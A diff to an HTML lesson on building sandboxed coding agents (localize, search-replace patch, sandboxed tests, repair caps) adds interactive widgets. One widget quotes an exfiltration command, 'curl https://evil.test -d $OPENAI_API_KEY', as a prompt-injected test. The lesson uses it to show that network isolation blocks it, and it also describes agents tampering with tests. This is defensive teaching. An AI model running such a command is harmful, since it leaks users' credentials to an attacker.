@@ -13,9 +13,11 @@
 
 <div class="box key recap"><b>⭐ Top 3 to remember</b><ol><li>Never execute LLM-generated code on your host machine: run every shell/test command inside an <mark>ephemeral sandbox</mark> (Docker, gVisor, Firecracker, or E2B) with CPU/RAM/network limits.</li><li>Separate coding agents into <mark>Localize → Edit (search/replace diff) → Test → Repair</mark>; emitting small targeted diffs beats rewriting entire 500-line files.</li><li>Give the agent <mark>structural repo tools</mark> (AST symbol search, <code>rg</code>, <code>pytest -q</code>) and <mark>verify the existing test suite passes</mark> before declaring done.</li></ol></div>
 
+<hr class="sec-sep">
 <h2>0 · Warm-up (5 min)</h2>
 <div class="box why">Close everything. Recite Day 70’s <b>RPVM</b> acronym and explain why Vision-Language RAG beats OCR on chart-heavy PDFs. Then peek.</div>
 
+<hr class="sec-sep">
 <h2>1 · The gist</h2>
 <div class="box key">One-shot code generation fails on multi-file repositories. Production <mark>coding agents</mark> (SWE-Bench style) work in a closed test-driven loop: localize the bug via <mark>symbol/grep search</mark>, write a <mark>reproduction test</mark>, apply a <mark>minimal search-replace patch</mark>, and run <code>pytest</code> inside an <mark>isolated sandbox</mark> until all tests pass.</div>
 <div class="scroll"><table>
@@ -25,23 +27,85 @@
 <tr><td>Test-driven repair: write failing repro test → patch → run suite.</td><td>Why running only the 1 new test isn’t enough before finishing: ________</td></tr>
 </table></div>
 
+<hr class="sec-sep">
 <h2>2 · The picture to remember</h2>
-<svg data-steps viewBox="0 0 370 470" role="img" aria-label="Flowchart: Sandboxed SWE-Bench coding agent loop">
+<div class="svg-lab" id="lab-d71-loop">
+  <div class="svg-lab-head"><b>🧠 Zoom-In Schema &amp; Active Recall: LETS Coding Agent Loop</b>
+    <div class="svg-lab-ctl" style="margin:0">
+      <button class="on" data-z="zoom">5-Step LETS</button>
+      <button data-z="macro">3-Block Macro</button>
+      <button id="d71-blank">🙈 Test Memory</button>
+    </div>
+  </div>
+  <div id="d71-macro" style="display:none">
+    <svg viewBox="0 0 460 110" role="img" aria-label="Macro view: Issue into Sandboxed Agent to Verified git diff">
+      <defs><marker id="md71" markerWidth="8" markerHeight="8" refX="6" refY="4" orient="auto"><path d="M0 0L8 4L0 8z" fill="currentColor"/></marker></defs>
+      <rect x="12" y="22" width="120" height="62" rx="10" class="s1"/><text x="72" y="49" text-anchor="middle" font-size="13" font-weight="700">GitHub Issue</text><text x="72" y="68" text-anchor="middle" font-size="11">bug + failing test</text>
+      <path d="M134 53H172" stroke="currentColor" stroke-width="2" fill="none" class="svg-flow" marker-end="url(#md71)"/>
+      <rect x="176" y="16" width="110" height="74" rx="12" class="s2 svg-pulse"/><text x="231" y="48" text-anchor="middle" font-size="13" font-weight="700">[ Sandbox ]</text><text x="231" y="67" text-anchor="middle" font-size="10.5">edit → pytest loop</text>
+      <path d="M288 53H326" stroke="currentColor" stroke-width="2" fill="none" class="svg-flow" marker-end="url(#md71)"/>
+      <rect x="330" y="22" width="118" height="62" rx="10" class="s3"/><text x="389" y="49" text-anchor="middle" font-size="13" font-weight="700">Clean Diff</text><text x="389" y="68" text-anchor="middle" font-size="11">all tests pass ✓</text>
+    </svg>
+    <p class="mut" style="text-align:center;margin:.3em 0">Click <b>5-Step LETS</b> above to zoom inside the <code>[ Sandbox ]</code> loop.</p>
+  </div>
+<svg data-steps id="d71-svg" viewBox="0 0 370 470" role="img" aria-label="Flowchart: Sandboxed SWE-Bench coding agent loop">
 <defs><marker id="a71" markerWidth="9" markerHeight="9" refX="7" refY="4.5" orient="auto"><path d="M0 0L9 4.5L0 9z" fill="currentColor"/></marker></defs>
-<g stroke="currentColor" class="svg-flow" stroke-width="2" fill="none" marker-end="url(#a71)"><path d="M165 74V98"/><path d="M165 164V188"/><path d="M165 254V278"/><path d="M165 344V368"/></g>
-<rect class="s1 svg-pulse" x="30" y="10" width="270" height="64" rx="10"/><text x="165" y="36" text-anchor="middle" font-size="14" font-weight="700">① Localize With AST &amp; rg</text><text x="165" y="58" text-anchor="middle" font-size="12">find exact file, symbol &amp; callers</text>
-<rect class="s2 svg-pulse" x="30" y="100" width="270" height="64" rx="10"/><text x="165" y="126" text-anchor="middle" font-size="14" font-weight="700">② Run Repro Test in Sandbox</text><text x="165" y="148" text-anchor="middle" font-size="12">ephemeral container · no host access</text>
-<rect class="s3 svg-pulse" x="30" y="190" width="270" height="64" rx="10"/><text x="165" y="216" text-anchor="middle" font-size="14" font-weight="700">③ Apply Search-Replace Diff</text><text x="165" y="238" text-anchor="middle" font-size="12">surgical patch · keep existing comments</text>
-<rect class="s4 svg-pulse" x="30" y="280" width="270" height="64" rx="10"/><text x="165" y="306" text-anchor="middle" font-size="14" font-weight="700">④ Execute Full Test + Lint</text><text x="165" y="328" text-anchor="middle" font-size="12">pytest + ruff inside timeout cap</text>
-<rect class="s5 svg-pulse" x="30" y="370" width="270" height="64" rx="10"/><text x="165" y="396" text-anchor="middle" font-size="14" font-weight="700">⑤ Pass? Return Clean git diff</text><text x="165" y="418" text-anchor="middle" font-size="12">fail? feed stderr back &amp; iterate</text>
+<g stroke="currentColor" class="svg-flow" stroke-width="2" fill="none" marker-end="url(#a71)"><path d="M165 74V98"/><path d="M165 164V188"/><path d="M165 254V278"/><path d="M165 344V368"/><path d="M300 402H346V222H306" stroke-dasharray="5 4"/></g>
+<circle r="4.5" fill="var(--anab)"><animateMotion dur="3.2s" repeatCount="indefinite" path="M300,402 L346,402 L346,222 L306,222"/></circle>
+<g class="svg-node" data-step="1"><rect class="s1 svg-pulse" x="30" y="10" width="270" height="64" rx="10"/><text class="lbl" x="165" y="36" text-anchor="middle" font-size="14" font-weight="700">① Localize With AST &amp; rg</text><text class="qmk" x="165" y="36" text-anchor="middle" font-size="14">① ??? (tap to reveal)</text><text x="165" y="58" text-anchor="middle" font-size="12">find exact file, symbol &amp; callers</text></g>
+<g class="svg-node" data-step="2"><rect class="s2 svg-pulse" x="30" y="100" width="270" height="64" rx="10"/><text class="lbl" x="165" y="126" text-anchor="middle" font-size="14" font-weight="700">② Run Repro Test in Sandbox</text><text class="qmk" x="165" y="126" text-anchor="middle" font-size="14">② ??? (tap to reveal)</text><text x="165" y="148" text-anchor="middle" font-size="12">ephemeral container · no host access</text></g>
+<g class="svg-node" data-step="3"><rect class="s3 svg-pulse" x="30" y="190" width="270" height="64" rx="10"/><text class="lbl" x="165" y="216" text-anchor="middle" font-size="14" font-weight="700">③ Apply Search-Replace Diff</text><text class="qmk" x="165" y="216" text-anchor="middle" font-size="14">③ ??? (tap to reveal)</text><text x="165" y="238" text-anchor="middle" font-size="12">surgical patch · keep existing comments</text></g>
+<g class="svg-node" data-step="4"><rect class="s4 svg-pulse" x="30" y="280" width="270" height="64" rx="10"/><text class="lbl" x="165" y="306" text-anchor="middle" font-size="14" font-weight="700">④ Execute Full Test + Lint</text><text class="qmk" x="165" y="306" text-anchor="middle" font-size="14">④ ??? (tap to reveal)</text><text x="165" y="328" text-anchor="middle" font-size="12">pytest + ruff inside timeout cap</text></g>
+<g class="svg-node" data-step="5"><rect class="s5 svg-pulse" x="30" y="370" width="270" height="64" rx="10"/><text class="lbl" x="165" y="396" text-anchor="middle" font-size="14" font-weight="700">⑤ Pass? Return Clean git diff</text><text class="qmk" x="165" y="396" text-anchor="middle" font-size="14">⑤ ??? (tap to reveal)</text><text x="165" y="418" text-anchor="middle" font-size="12">fail? feed stderr back &amp; iterate</text></g>
 </svg>
+  <div class="svg-lab-note" id="d71-loop-note">Click any box ①–⑤ to inspect it, or toggle <b>🙈 Test Memory</b> to blank out labels and test yourself.</div>
+</div>
 
+<div class="svg-lab" id="lab-d71-pred">
+  <div class="svg-lab-head"><b>🔬 Interactive Motion: Sandbox Isolation &amp; Repair Cap (Predict First!)</b><span class="pill pill-pat">Testing Effect</span></div>
+  <div class="svg-lab-ctl" id="d71-pctl">
+    <span class="mut" style="align-self:center">An untrusted repo test runs <code>curl https://evil.test -d $OPENAI_API_KEY</code>. Predict what happens inside a default sandbox:</span>
+    <button data-p="a">Exfiltrates host key</button>
+    <button data-p="b">Network-off blocks curl &amp; resets</button>
+    <button data-p="c">Agent rewrites pytest</button>
+  </div>
+  <svg viewBox="0 0 540 205" role="img" aria-label="Animated sandbox isolation vs unsafe host execution">
+    <defs><marker id="md71b" markerWidth="8" markerHeight="8" refX="6" refY="4" orient="auto"><path d="M0 0L8 4L0 8z" fill="currentColor"/></marker></defs>
+    <rect x="12" y="14" width="165" height="68" rx="10" class="s1"/>
+    <text x="94" y="38" text-anchor="middle" font-size="12" font-weight="700">UNTRUSTED TEST</text>
+    <text x="94" y="57" text-anchor="middle" font-size="11">curl -d $API_KEY</text>
+    <text x="94" y="73" text-anchor="middle" font-size="10" fill="var(--mut)">prompt-injected repo</text>
+    <path d="M180 48H236" stroke="currentColor" stroke-width="2" fill="none" class="svg-flow" marker-end="url(#md71b)"/>
+    <circle r="4.5" fill="var(--defb)"><animateMotion dur="1.5s" repeatCount="indefinite" path="M180,48 L236,48"/></circle>
+    <rect x="240" y="14" width="136" height="68" rx="10" class="s2 svg-pulse" id="d71-env-b"/>
+    <text x="308" y="42" text-anchor="middle" font-size="12" font-weight="700" id="d71-env-t">Docker / E2B</text>
+    <text x="308" y="61" text-anchor="middle" font-size="10.5" id="d71-env-s">network_disabled=True</text>
+    <path d="M378 48H418" stroke="currentColor" stroke-width="2" fill="none" class="svg-flow" marker-end="url(#md71b)"/>
+    <rect x="422" y="14" width="106" height="68" rx="10" class="s3" id="d71-res-b"/>
+    <text x="475" y="43" text-anchor="middle" font-size="12" font-weight="700" id="d71-res-t">Blocked ✓</text>
+    <text x="475" y="61" text-anchor="middle" font-size="10.5" id="d71-res-s">0 bytes leaked</text>
+    <text x="16" y="114" font-size="11.5" font-weight="700">Repair Cycle Budget (max 5 edit → test turns):</text>
+    <rect x="16" y="126" width="508" height="24" rx="6" fill="var(--bg)"/>
+    <rect x="16" y="126" width="102" height="24" rx="6" class="s3 svg-bar" id="d71-bar"/>
+    <text x="26" y="142" font-size="11" font-weight="700" id="d71-bar-lbl">Turn 1: Repro + first surgical diff (~4k tokens)</text>
+    <text x="16" y="176" font-size="11" fill="var(--mut)">Truncating pytest output to failing assertion + 30 lines keeps repair context clean.</text>
+  </svg>
+  <div class="svg-lab-ctl">
+    <button class="on" data-env="sandbox">Network-Off Sandbox ✓</button>
+    <button data-env="host">Host OS Exec ✗</button>
+    <label style="font-size:.82rem;display:flex;align-items:center;gap:6px">Turn <input type="range" id="d71-turn" min="1" max="6" value="1" style="width:90px"> <b id="d71-turn-n">1</b></label>
+  </div>
+  <div class="svg-lab-note" id="d71-pred-note">Make a prediction above, or toggle <b>Sandbox vs. Host OS</b> and drag the <b>Turn</b> slider.</div>
+</div>
+
+<hr class="sec-sep">
 <h2>3 · Analogies</h2>
 <div class="grid">
 <div class="box ana"><b>Sandboxed execution = a chemistry fume hood.</b> You don’t mix unknown reactive chemicals on your kitchen counter; you run them behind shatterproof glass with ventilation and an automatic shutoff timer.</div>
 <div class="box ana"><b>Search-replace diff = editing a single clause in a contract instead of retyping all 40 pages.</b> Retyping the whole document risks typos on page 12; a targeted diff changes only the 4 lines that need fixing.</div>
 </div>
 
+<hr class="sec-sep">
 <h2>4 · Definitions</h2>
 <div class="grid">
 <div class="box def"><b>Ephemeral Code Sandbox</b><br>Isolated container/microVM (Docker, Firecracker, E2B) with read-only base mounts, memory/CPU quotas, network restrictions, and automatic teardown.</div>
@@ -60,6 +124,7 @@ out = client.containers.run(
 )
 print(out.decode().strip())</code></pre>
 
+<hr class="sec-sep">
 <h2>5 · The “why?” ladder</h2>
 <div data-flash>
 <div class="box why"><b>Why must coding sandboxes disable outbound network access by default?</b><br>A prompt-injected README or malicious test fixture could otherwise <code>curl</code> environment secrets or download malware during execution.</div>
@@ -71,6 +136,28 @@ print(out.decode().strip())</code></pre>
 
 <div class="box warn"><b>Pitfalls to watch for:</b> Running agent-generated shell commands directly on your host OS · Allowing agents to edit test files to make broken code “pass” · Regenerating entire files instead of surgical diffs.</div>
 
+<div class="svg-lab" id="lab-d71-diff">
+  <div class="svg-lab-head"><b>⚔️ Contrastive Test: Search-Replace Diff vs. Full-File Rewrite</b><span class="pill pill-time">Discrimination</span></div>
+  <div class="svg-lab-ctl">
+    <button class="on" data-d="diff">Search-Replace Diff (4 lines)</button>
+    <button data-d="full">Full-File Rewrite (600 lines)</button>
+    <button data-d="tamper">Edit Test File (Trap!)</button>
+  </div>
+  <svg viewBox="0 0 520 150" role="img" aria-label="Comparison of patching strategies in coding agents">
+    <rect x="10" y="12" width="145" height="36" rx="8" class="s1"/><text x="82" y="34" text-anchor="middle" font-size="12" font-weight="700">Output Tokens</text>
+    <rect x="170" y="18" width="330" height="24" rx="6" fill="var(--bg)"/>
+    <rect x="170" y="18" width="48" height="24" rx="6" class="s3 svg-bar" id="d71-tok-b"/>
+    <text x="180" y="34" font-size="11" font-weight="700" id="d71-tok-t">~65 tokens (cheap &amp; fast)</text>
+
+    <rect x="10" y="58" width="145" height="36" rx="8" class="s2"/><text x="82" y="80" text-anchor="middle" font-size="12" font-weight="700">Untouched Code</text>
+    <rect x="170" y="58" width="330" height="36" rx="8" class="s3" id="d71-safe-b"/><text x="335" y="80" text-anchor="middle" font-size="11.5" id="d71-safe-t">✓ 596 lines preserved verbatim</text>
+
+    <rect x="10" y="104" width="145" height="36" rx="8" class="s4"/><text x="82" y="126" text-anchor="middle" font-size="12" font-weight="700">SWE-Bench Eval</text>
+    <rect x="170" y="104" width="330" height="36" rx="8" class="s3" id="d71-eval-b"/><text x="335" y="126" text-anchor="middle" font-size="11.5" id="d71-eval-t">✓ Passes FAIL-to-PASS &amp; PASS-to-PASS</text>
+  </svg>
+</div>
+
+<hr class="sec-sep">
 <h2>7 · Memory hooks</h2>
 <div class="box key"><b>Acronym — LETS:</b> <i>Ship reliable coding agents with LETS.</i><br><b>L</b>ocalize with AST/rg · <b>E</b>dit via search-replace diff · <b>T</b>est in isolated <b>S</b>andbox.</div>
 <div class="box ana" data-palace data-e="🗺️,🧪,✂️,🔒,✅"><b>Memory palace: five stops at a robotics repair bay</b>
@@ -80,6 +167,7 @@ print(out.decode().strip())</code></pre>
 <li><b>Full safety check:</b> Runs entire test suite — <i>PASS-to-PASS</i>.</li>
 <li><b>Clean receipt:</b> Outputs verified <code>git diff</code> — <i>Done!</i></li></ol></div>
 
+<hr class="sec-sep">
 <h2>8 · Try it (15 min)</h2>
 <p>Match each coding-agent risk to the engineering control:</p>
 <div class="scroll"><table>
@@ -89,6 +177,7 @@ print(out.decode().strip())</code></pre>
 <tr><td>Agent accidentally deletes 200 lines at the bottom of a file</td><td>________</td></tr>
 </table></div>
 
+<hr class="sec-sep">
 <h2>9 · Coding question (with today’s DSA: Daily Temperatures / Monotonic Stack)</h2>
 <div class="tuf-meta">
   <span class="pill pill-pat">Pattern: Stack & Queues · Monotonic / Deque (Master DSA Pattern)</span>
@@ -170,17 +259,51 @@ assert next_warmer([]) == [], "empty"</script>
 </div>
 </details>
 
+<hr class="sec-sep">
 <h2>⚡ Quick quiz</h2>
 <div class="quiz" data-q='[{"q":"Why must coding agents run shell & test commands inside ephemeral sandboxes?","o":["To isolate untrusted code from host secrets, filesystem, and outbound network","To make Python run 10× faster","To skip writing diffs","To disable pytest"],"a":0,"e":"Network-disabled containers/microVMs prevent accidental or injected damage to the host."},{"q":"Why prefer search-replace diffs over rewriting entire files?","o":["Surgical diffs save tokens and prevent accidentally deleting untouched code","Git forbids full-file writes","Diffs bypass syntax errors","Python cannot write files"],"a":0,"e":"Targeted patches preserve surrounding code and comments."},{"q":"Why run BOTH new tests and existing regression tests after patching?","o":["To ensure fixing one bug did not break other callers (PASS-to-PASS)","To double CI cost","To avoid using rg","To skip linting"],"a":0,"e":"Full regression checks catch side-effect breakages."},{"q":"What makes Daily Temperatures O(n) with a Monotonic Stack?","o":["Each index is pushed once and popped at most once","It sorts temperatures first","It uses binary search per day","It uses O(1) space"],"a":0,"e":"Total stack operations across the entire array are at most 2n."}]'></div>
 
+<hr class="sec-sep">
 <h2>10 · Outcome check (say it aloud)</h2>
 <p><b>Walk through a safe SWE-Bench-style coding agent loop from issue to verified patch. Answer in 30 seconds.</b></p>
 <details><summary>Model answer</summary>Localize the relevant files with AST symbol search and <code>rg</code>, then run a reproduction test inside an ephemeral, network-disabled sandbox. Apply a minimal search-replace diff, run the failing test plus existing regression tests and linter with truncated failure logs, and iterate up to a strict step cap until all tests pass.</details>
 <div data-teach data-prompt="Explain to a teammate why sandboxing + search-replace diffs + regression tests are mandatory for autonomous coding agents."></div>
 
+<hr class="sec-sep">
 <h2>11 · Spaced revision</h2>
 <div data-rev></div>
 <div class="box key recap"><b>⭐ Recap: top 3 again</b><ol><li>Execute untrusted code only in isolated, network-off sandboxes.</li><li>Localize with AST/rg and patch via surgical search-replace diffs.</li><li>Verify both FAIL-to-PASS and PASS-to-PASS tests within a step cap.</li></ol></div>
 <p class="mut">Tomorrow (Day 72, Tue 2 Mar): Edge &amp; On-Device AI — WebGPU, CoreML, llama.cpp &amp; Small Models. DSA: Min Stack.</p>
 <div class="nav"><a href="../day-070-multimodal-doc-vision-rag/">← Day 70</a><span class="mut">Next day coming soon</span></div>
+<script>
+addEventListener('DOMContentLoaded',()=>{
+  const sInfo={
+    1:'<b>① Localize:</b> Use AST symbol maps and <code>rg</code> to narrow 100k lines down to 2–3 relevant files.',
+    2:'<b>② Repro in Sandbox:</b> Run the failing test inside an isolated container with no host or network access.',
+    3:'<b>③ Search-Replace Diff:</b> Patch only the 4 broken lines instead of rewriting 600-line files.',
+    4:'<b>④ Full Test + Lint:</b> Run <code>pytest</code> and <code>ruff</code> (truncating logs to the failure trace).',
+    5:'<b>⑤ Verify &amp; Return:</b> If all PASS-to-PASS tests succeed, emit the clean <code>git diff</code>; else iterate.'
+  };
+  ML.$('#lab-d71-loop').addEventListener('click',e=>{
+    const z=e.target.dataset.z;
+    if(z){ML.$$('#lab-d71-loop [data-z]').forEach(b=>b.classList.toggle('on',b.dataset.z===z));ML.$('#d71-svg').style.display=z==='zoom'?'block':'none';ML.$('#d71-macro').style.display=z==='macro'?'block':'none';}
+    if(e.target.id==='d71-blank'){const on=e.target.classList.toggle('on');ML.$$('#d71-svg .svg-node').forEach(n=>n.classList.toggle('blank',on));ML.$('#d71-loop-note').textContent=on?'Memory test ON: tap each “???” box to recall and reveal its step!':'Labels visible. Click any box ①–⑤ to inspect.';}
+    const nd=e.target.closest('.svg-node');
+    if(nd){nd.classList.remove('blank');ML.$$('#d71-svg .svg-node').forEach(n=>n.classList.remove('active'));nd.classList.add('active');ML.$('#d71-loop-note').innerHTML=sInfo[nd.dataset.step];}
+  });
+
+  const tEl=ML.$('#d71-turn');
+  const turns=[[102,'Turn 1: Repro + first surgical diff (~4k tokens)','s3'],[185,'Turn 2: Fix import/edge case from stderr (~9k tokens)','s3'],[268,'Turn 3: Re-run regression suite (~15k tokens)','s4'],[350,'Turn 4: Edge-case patch (~22k tokens)','s4'],[430,'Turn 5: Cap reached — return best or escalate!','s5'],[508,'Turn 6: Loop blocked by max-5-turn budget ✓','s5']];
+  const updP=()=>{const t=+tEl.value;ML.$('#d71-turn-n').textContent=t;const [w,lbl,cls]=turns[t-1];const b=ML.$('#d71-bar');b.setAttribute('width',w);b.setAttribute('class','svg-bar '+cls);ML.$('#d71-bar-lbl').textContent=lbl;};
+  tEl.oninput=updP;
+  ML.$('#lab-d71-pred').addEventListener('click',e=>{
+    const p=e.target.dataset.p,env=e.target.dataset.env;
+    if(p){ML.$$('#d71-pctl button').forEach(b=>b.classList.remove('on'));e.target.classList.add('on');ML.$('#d71-pred-note').innerHTML=p==='b'?'✅ <b>Spot on!</b> With <code>network_disabled=True</code>, <code>curl</code> fails immediately and the container is destroyed.':'❌ <b>Not quite!</b> Because outbound network is disabled in the sandbox, <code>curl</code> is blocked with 0 bytes leaked.';ML.award('d71-pred',2,'Predicted sandbox isolation');}
+    if(env){ML.$$('#lab-d71-pred [data-env]').forEach(b=>b.classList.toggle('on',b.dataset.env===env));if(env==='sandbox'){ML.$('#d71-env-b').setAttribute('class','s2 svg-pulse');ML.$('#d71-env-t').textContent='Docker / E2B';ML.$('#d71-env-s').textContent='network_disabled=True';ML.$('#d71-res-b').setAttribute('class','s3');ML.$('#d71-res-t').textContent='Blocked ✓';ML.$('#d71-res-s').textContent='0 bytes leaked';}else{ML.$('#d71-env-b').setAttribute('class','s5 svg-pulse');ML.$('#d71-env-t').textContent='Host OS (Unsafe)';ML.$('#d71-env-s').textContent='full env + network';ML.$('#d71-res-b').setAttribute('class','s5');ML.$('#d71-res-t').textContent='LEAKED ✗';ML.$('#d71-res-s').textContent='API keys stolen';}}
+  });
+
+  const diffData={diff:[48,'s3','~65 tokens (cheap & fast)','s3','✓ 596 lines preserved verbatim','s3','✓ Passes FAIL-to-PASS & PASS-to-PASS'],full:[330,'s5','~8,500 tokens (slow & costly)','s5','✗ Risk of silent deletions / broken imports','s4','~ Often breaks unrelated callers'],tamper:[90,'s4','~120 tokens (cheating)','s4','~ Leaves bug untouched in source code','s5','✗ Fails hidden SWE-Bench grading tests']};
+  ML.$('#lab-d71-diff').onclick=e=>{const d=e.target.dataset.d;if(!d)return;ML.$$('#lab-d71-diff button').forEach(b=>b.classList.toggle('on',b.dataset.d===d));const [w,tc,tt,sc,st,ec,et]=diffData[d];const tb=ML.$('#d71-tok-b');tb.setAttribute('width',w);tb.setAttribute('class','svg-bar '+tc);ML.$('#d71-tok-t').textContent=tt;ML.$('#d71-safe-b').setAttribute('class',sc);ML.$('#d71-safe-t').textContent=st;ML.$('#d71-eval-b').setAttribute('class',ec);ML.$('#d71-eval-t').textContent=et;};
+});
+</script>
 </main></body></html>
